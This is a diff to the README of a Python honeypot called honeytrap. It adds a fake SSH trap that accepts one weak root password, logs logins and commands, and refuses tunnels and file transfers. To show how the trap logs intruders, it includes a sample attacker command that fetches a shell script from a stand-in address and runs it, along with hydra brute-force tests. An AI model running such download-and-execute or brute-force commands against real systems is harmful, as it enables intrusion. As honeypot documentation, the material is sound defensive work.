@@ -3,14 +3,15 @@
 A honeypot: a server that nobody should use. It has no real service and no real data, so everybody
 who connects to it is worth a look. honeytrap records who came, and what they sent.
 
-**In progress.** Today there are two traps: `http`, a false web server, and `silent`, an open port that
-never answers. The trap for SSH is the next step in the [roadmap](../../ROADMAP.md). All traps use the
-same core: the limits and the event log on this page.
+**In progress.** There are three traps: `http`, a false web server, `ssh`, a false SSH server, and `silent`,
+an open port that never answers. A database for the events is the next step in the
+[roadmap](../../ROADMAP.md). All traps use the same core: the limits and the event log on this page.
 
 ```console
-$ honeytrap run --log events.jsonl --http 8080 --tcp 2222
+$ honeytrap run --log events.jsonl --http 8080 --ssh 2222 --tcp 2323
 honeytrap: http trap on 127.0.0.1 port 8080
-honeytrap: silent trap on 127.0.0.1 port 2222
+honeytrap: ssh trap on 127.0.0.1 port 2222
+honeytrap: silent trap on 127.0.0.1 port 2323
 ```
 
 ## The HTTP trap
@@ -76,6 +77,62 @@ The `kind` says what a request wants. It is found with simple words in the addre
 | `other` | HTTP, but none of these |
 | `malformed` | Not HTTP: TLS, Remote Desktop, or `GET` without a `/` |
 
+## The SSH trap
+
+It looks like Ubuntu, and one login is right: `root` with the password `123456`. After it comes a shell that is
+not real. Everything else is refused. All logins and all commands are recorded:
+
+```console
+$ sshpass -p 123456 ssh -p 2222 root@127.0.0.1 'uname -a; nproc; cd /tmp && wget http://192.0.2.9/x.sh; sh x.sh'
+Linux web01 6.8.0-45-generic #45-Ubuntu SMP PREEMPT_DYNAMIC Fri Aug 30 12:02:04 UTC 2024 x86_64 x86_64 x86_64 GNU/Linux
+2
+```
+
+Nothing was downloaded, and nothing was started. This is the log of one test with several addresses. One client
+wanted to send mail through this computer, and one had a terminal:
+
+```console
+$ jq -ac 'select(.event == "login") | [.source, .username, .password, .accepted]' events.jsonl
+["127.0.0.3","shop","c8b6c823...",false]
+["127.0.0.4","root","admin",false]
+["127.0.0.4","root","123456",true]
+["127.0.0.4","root","123456",true]
+["127.0.0.5","root","123456",true]
+$ jq -ac 'select(.event == "command") | [.source, .kind, .command]' events.jsonl
+["127.0.0.4","exec","uname -a; nproc; cd /tmp && wget http://192.0.2.9/x.sh; sh x.sh"]
+["127.0.0.5","shell","whoami"]
+["127.0.0.5","shell","free -m"]
+["127.0.0.5","shell","history -c"]
+["127.0.0.5","shell","exit"]
+$ jq -ac 'select(.event == "forward") | [.source, .kind, .host, .port]' events.jsonl
+["127.0.0.4","connect","mail.example.com",25]
+```
+
+The first line is the interesting one. This password (I made it shorter here) was only in the `/.env` of the
+HTTP trap, and only 127.0.0.2 has seen it. The same `jq` command as above finds it:
+
+```console
+{"given_to":"127.0.0.2","used_by":"127.0.0.3"}
+```
+
+**There is no real shell.** `shell.py` has a table with 14 commands and their answers. A command is only a key in this
+table. What is not in it, such as `wget`, gets no answer, and this looks like success. So a program goes on and
+shows its next step. No text of the client comes back, with one exception: in a terminal, a person must see
+what they type. There, control characters are shown as `^[`, and never sent back as they are.
+
+**The encryption is not mine.** [asyncssh](https://asyncssh.readthedocs.io) does the protocol, because nobody should
+write this alone. But it is a big program that is made to be useful, and a honeypot wants the opposite.
+So some things are switched off:
+
+| Switched off | Why |
+|---|---|
+| Tunnels (`ssh -L`, `-R`, `-D`) | Or attackers reach others through this computer, and the victim sees our address |
+| Forwarding of the agent and of X11 | Both open a socket here. For the agent, asyncssh allows it if you say nothing |
+| `sftp` and `scp` | No file of an attacker is saved |
+| Compression | 16 KB can be 16 MB after it is unpacked. Then no limit would help |
+| Slow keys (group 16 and 18) | While one client gets its key, all others wait. Group 18 needs 7 times longer |
+| Its line editor | It loses a line that is not finished when the client leaves |
+
 ## The silent trap
 
 Many programs speak first, so even a port that says nothing learns a lot. In another run, I used
@@ -101,15 +158,16 @@ terminals this begins a command. `jq -r` even prints the escape character.
 ## Install and run
 
 Needs Python 3.11 or newer. I tested it on Linux. It should run on macOS too, but not on Windows.
-There are no runtime dependencies.
+`asyncssh` is the only package it needs, and this one brings `cryptography`.
 
 ```bash
 cd projects/07-honeytrap
 python3 -m venv .venv && . .venv/bin/activate
 pip install -e ".[dev]"
 
-honeytrap run --log events.jsonl --http 8080 --tcp 2222     # stop it with Ctrl+C
+honeytrap run --log events.jsonl --http 8080 --ssh 2222     # stop it with Ctrl+C
 curl http://127.0.0.1:8080/.env                             # in a second terminal
+ssh -p 2222 root@127.0.0.1                                  # the password is 123456
 ```
 
 Only your own computer can reach it. To open it for others, use `--host` with an address of this
@@ -120,6 +178,7 @@ nothing else on it. A container for this is a later step in the roadmap.
 |---|---|---|
 | `--log FILE` | | Add the events to this file |
 | `--http PORT` | | A port for the HTTP trap. Repeat it for more ports |
+| `--ssh PORT` | | The same for the SSH trap |
 | `--tcp PORT` | | The same for the silent trap. At least one port is necessary |
 | `--host ADDRESS` | 127.0.0.1 | An IPv4 or IPv6 address, not a name |
 | `--max-connections N` | 200 | Clients at the same time |
@@ -127,7 +186,7 @@ nothing else on it. A container for this is a later step in the roadmap.
 | `--max-per-minute N` | 60 | New connections from one address |
 | `--idle-seconds N` | 30 | End a client that sends nothing |
 | `--max-seconds N` | 300 | End every client after this time |
-| `--max-bytes N` | 16,384 | Read this much from a client |
+| `--max-bytes N` | 16,384 | Read this much from a client. With SSH, it is a bit different: see "Limits for SSH" |
 | `--max-log-mb N` | 1,000 | Stop when the log has this size |
 
 | Exit code | Meaning |
@@ -143,18 +202,30 @@ nothing else on it. A container for this is a later step in the roadmap.
 | `started` | All ports are open | `version`, `listeners`, `limits` |
 | `connect` | A client comes in | `source_port`, `trap`, `address`, `port` |
 | `request` | The HTTP trap has a request, or the client left in the middle of it | See below |
+| `login` | Each try to log in with SSH | `username`, `password` or `key`, `accepted`, `agent` |
+| `command` | Each command for the SSH trap | `command`, and the `kind`: `exec` (`ssh host id`), `shell` (one line) or `subsystem` (`sftp`) |
+| `forward` | A client wants a tunnel | `host`, `port`, and the `kind`: `connect` (`ssh -L`) or `listen` (`ssh -R`) |
 | `data` | At the end of a client who sent something | `data` |
 | `error` | A trap has a bug | `type`, `function`, `line` |
 | `disconnect` | The client is gone | `reason`, `seconds`, `received` (bytes) |
 | `status` | Every 60 seconds, also if nothing happens | The numbers below |
 | `stopped` | The end | `reason`, and the numbers below |
 
-`connect`, `request`, `data`, `error` and `disconnect` also have the `id` of the connection and the `source`.
+All events about a client also have the `id` of the connection and the `source`.
 
 A `request` has the `kind`, the `method`, the `target` (the address with everything after `?`), the
 `agent` (the program, as it says itself), the `username` and `password` if there are any, the `bait` if
 the false password was sent, and the `status` of the answer. `null` means that there was none. Each of
 them is cut after 200 characters. This is only for a quick look: `data` always has every byte.
+
+A `command` that ends with `\u0003` was typed in a terminal, and then cancelled with Ctrl+C.
+
+In a `login`, the `agent` is the program of the client, as it says itself. The `key` is only the fingerprint, and a
+key is never accepted. But if the same key comes from two addresses, it is the same person.
+
+**With SSH, the event `data` has only the beginning**: the version of the client, and the lists of algorithms that it
+knows. They are different for each program. After this, everything is encrypted, and the keys are never
+saved. So nobody could read it later, and it would only fill the log.
 
 | `reason` | Who ended the connection |
 |---|---|
@@ -187,9 +258,23 @@ In `data` and `request`, each character is one byte (latin-1), so nothing is los
    It writes the `request` first, and answers then.
 5. **Answer** (`decoys.py`). `answer_for` looks for the page, and `classify` for the `kind`. These are
    two questions: what is there, and what did they want?
-6. **Record** (`eventlog.py`). One event is one line of JSON, and it is written at once.
-7. **Stop.** All tasks are in one `TaskGroup`. If the log fails, the task that notices it raises
+6. **SSH** (`sshtrap.py`). asyncssh wants a socket, but it must not get the one of the client, or it would read
+   without a limit. So it gets one end of a `socketpair()`, a cable inside the program. Two small functions
+   copy the bytes between the other end and the `Connection`. `Visitor` says who can log in, and `Session` is
+   the false shell. The answers are in `shell.py`.
+7. **Record** (`eventlog.py`). One event is one line of JSON, and it is written at once.
+8. **Stop.** All tasks are in one `TaskGroup`. If the log fails, the task that notices it raises
    `LogFailed`, and the group cancels all others.
+
+### Limits for SSH
+
+One key that somebody presses is 1 byte, but a packet of 36 bytes. With 16 KB from the network, a person could
+press only 390 keys. So there are two limits:
+
+- **The log**: 16,384 characters for all that the client writes, and for all that we answer. Each event costs 50 more.
+- **The network**: 4 times `--max-bytes`. This is for the processor, because each packet has to be decrypted.
+
+Both end the connection with `size`. There are 6 tries for a login, as in OpenSSH.
 
 ## An attacker against the honeypot
 
@@ -208,6 +293,12 @@ The limits are here because the client is an enemy. I tried these attacks on the
 | 480,575 HTTP connections in 20 seconds from 4 addresses | 480 of them answered. 26 MB of memory. Somebody else got the page in less than 1 ms |
 | 2,214 requests of the scripts `http-enum` and `http-git` of `nmap` | No error in the trap |
 | 1 MB of `"`, `%`, `&` or `\` in one request, with a larger `--max-bytes` | Less than 0.2 seconds, and with the normal 16 KB less than 3 ms |
+| `hydra` against SSH, 8 passwords | It found `123456` and stopped. All 6 tries that it made are in the log |
+| `nmap -sV` on the SSH port | It says: `OpenSSH 9.6p1 Ubuntu 3ubuntu13.5` |
+| `ssh -L`, `-R`, `-A`, `sftp`, `scp` | All refused, and recorded except `-A`. A web server behind the tunnel got no request |
+| 310,767 SSH connections in 20 seconds from 4 addresses | 240 of them answered. 51 MB of memory. Somebody else logged in 35 times, and it took 36 ms at most |
+| 24,000 damaged SSH connections: changed bytes in the beginning, or false packets after the login | No error in the trap, no file and no connection left open |
+| 15,000 keys in one packet | The others wait 8 ms. At first, it was **8.6 seconds** |
 
 The flood showed that my first version was too weak. It limited only how many connections are open at
 the same time. 4 clients with short connections wrote **250 MB of log in each second**, because an unusual
@@ -218,6 +309,11 @@ hours.
 `nmap` showed the second mistake. At first, every address with `/admin` or `/login` in it had the login
 page, to catch more passwords. `http-enum` found **323 admin folders**, and also Cisco, Citrix and
 McAfee, all on one server. Nobody believes this. Now it finds 7 pages.
+
+The third mistake was in the terminal of the SSH trap. It sent each key back in its own packet, and each packet
+has to be encrypted. So one client with one packet could stop the whole honeypot for 8.6 seconds, and
+again, and again. Now everything that comes together is answered together. A test that failed only on a busy computer
+showed me this.
 
 ## Security decisions
 
@@ -231,6 +327,10 @@ McAfee, all on one server. Nobody believes this. Now it finds 7 pages.
 | Refused clients are counted, but not written | One line for each of them would help the flood. Their address is in the log already, because the limit is for addresses with other connections |
 | An IPv6 network (/64) counts as one address | One customer has 2<sup>64</sup> addresses |
 | All answers are fixed, and none has a part of the request in it | Or the honeypot could be used to attack others, for example with a link that runs a script |
+| One SSH login is right, and not every one | One account has one password. If all of them work, every program sees that this is a trap |
+| A command without an answer is not an error | "command not found" ends a program. We want to see what it does next |
+| The host keys of SSH are only in memory | There is no secret on the disk. The price is a new key after each start |
+| An error in a function that asyncssh calls is kept, and raised again later | asyncssh catches every error, also "the log is full". Then the honeypot would go on without a log |
 | The false password is made with HMAC from the address of the client | It needs no memory, and a client that asks twice sees the same file. The key is random and new at each start |
 | Everything unusual is a 404, and not a page that invites | See above. A trap that nobody believes catches nobody |
 | The login page says `noindex` | A real person should not find it with a search engine, and try a real password |
@@ -256,6 +356,17 @@ McAfee, all on one server. Nobody believes this. Now it finds 7 pages.
 - **An attacker can find out that this is a honeypot.** The login page is the same at five addresses,
   `/.git` has only two files, and there is one answer for each connection. It is good enough for
   programs that try every server, but it does not fool a careful person.
+- **This is also true for SSH.** `ls` shows nothing, `echo hello` does not answer, and the arrow keys show `^[[A`.
+  The password `123456` is in this public repository. In the list of algorithms, there are some that OpenSSH does
+  not have. After a restart, there is a new host key, and a client that comes back gets a warning.
+- **Some SSH logins are not recorded.** If a name or a password is not UTF-8, or has a control character, asyncssh ends the
+  connection before it asks this program. The log has only `connect`, `data` and `disconnect` then. Some special
+  characters are changed to normal ones, for example `①` to `1`.
+- **One SSH command with more than 64 KB is lost**, because it can be decrypted only as a whole. The `reason` is `size`.
+- Bytes that are not UTF-8 are in a `command` as `\xff`. If somebody really types `\xff`, it looks the same.
+- With SSH, one address can fill 1,000 MB of log in about an hour: 60 connections in a minute, and up to 283 KB for each.
+- asyncssh is a big program that reads what attackers send. A mistake in it is a mistake here. Update it, and do not
+  run this as root.
 - **The `kind` is a guess from the address.** An attack in a header, such as Log4Shell in the
   `User-Agent`, is in `data`, but its `kind` is `home` or `other`. A normal page called `/shelley` is an
   `exploit`.
@@ -284,6 +395,6 @@ The tests start the honeypot on 127.0.0.1 and attack it with normal sockets. The
 computer. On Linux, all of 127.0.0.0/8 is the same computer, so one test can be clients from many
 addresses. On macOS, these tests need more addresses on `lo0`.
 
-I also broke the code in small ways, to see if a test notices. In the core, 205 of 222 are noticed, and
-in the HTTP trap 349 of 360. The others are things such as a file that is not closed just before the
+I also broke the code in small ways, to see if a test notices. In the core, 205 of 222 are noticed,
+in the HTTP trap 349 of 360, and in the SSH trap 274 of 295. The others are things such as a file that is not closed just before the
 program ends, or a key of 33 bytes and not 32. No limit is among them.
